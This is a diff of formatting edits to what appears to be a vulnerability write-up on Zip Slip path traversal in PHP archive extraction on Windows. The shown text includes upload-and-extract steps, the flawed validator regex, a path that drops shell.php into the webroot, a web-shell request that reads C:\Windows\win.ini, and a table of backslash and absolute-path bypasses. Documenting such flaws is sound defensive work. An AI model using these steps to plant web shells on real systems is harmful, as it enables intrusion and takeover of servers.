@@ -32,9 +32,10 @@ with zipfile.ZipFile('traversal.zip', 'w') as zf:
 
 For H5P or other format-specific containers, rename `.zip` to expected extension (`.h5p`, `.nupkg`, etc.).
 
-4. Upload crafted archive via normal file upload interface.
+1. Upload crafted archive via normal file upload interface.
 
 5. Observe extraction behavior. Validator checks:
+
 ```php
 // Known-bad: only checks Unix separator /
 // Backslash traversal ..\..\ contains no / → regex doesn't match → not skipped
@@ -44,13 +45,14 @@ if (preg_match('/(^[\._]|\/[\._])/', $fileName) !== 0) {
 ```
 
 6. PHP extracts entry. On Windows, `ZipArchive::extractTo()` resolves `\` as path separator:
+
 ```php
 // ..\..\webroot\shell.php resolves relative to extraction root,
 // walks up two levels, writes into webroot
 $zip->extractTo($extractionDir, $fileName);
 ```
 
-7. Verify file written to traversal destination via HTTP request.
+1. Verify file written to traversal destination via HTTP request.
 
 ## Example Requests and Responses
 
@@ -123,7 +125,7 @@ GET /shell.php?cmd=type+C%3A%5CWindows%5Cwin.ini HTTP/1.1
 **Windows-specific bypass table:**
 
 | Bypass | Description |
-|--------|-------------|
+| --------|-------------|
 | `..\..\file` | Backslash traversal (Windows path separator) |
 | `\\.\\path` | Double-backslash UNC-style prefix |
 | `C:\absolute\path` | Absolute Windows path (PHP version dependent) |
